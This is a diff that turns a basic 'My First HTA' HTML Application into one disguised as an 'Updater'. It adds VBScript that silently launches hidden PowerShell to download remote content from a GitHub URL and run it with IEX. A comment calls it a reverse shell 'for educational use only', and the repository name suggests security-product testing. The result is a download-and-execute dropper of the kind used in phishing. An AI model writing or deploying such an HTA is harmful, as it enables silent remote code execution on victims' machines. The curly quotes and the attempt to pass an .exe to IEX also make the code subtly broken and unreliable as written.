@@ -1,13 +1,12 @@
-<!DOCTYPE html>
 <html>
 <head>
-  <title>My First HTA</title>
-  <HTA:APPLICATION 
-    ID="oHTA"
-    APPLICATIONNAME="MyBasicApp"
-    BORDER="thin"
-    SCROLL="no"
-    SINGLEINSTANCE="yes"
-  />
- 
+<HTA:APPLICATION id=”malApp” APPLICATIONNAME=”Updater” BORDER=”thin” SCROLL=”no” SINGLEINSTANCE=”yes”>
+</head>
+<script language=”VBScript”>
+‘ Very basic VBScript reverse shell example (for educational use only)
+
+Set objShell = CreateObject(“Wscript.Shell”)
+objShell.Run “cmd.exe /c powershell -nop -w hidden -c IEX(New-Object Net.WebClient).DownloadString('https://github.com/kernelPanicFriday\carbon-black-testing/raw/refs/heads/main/hello-secops.exe')", 0
+self.close
+</script>
 </html>
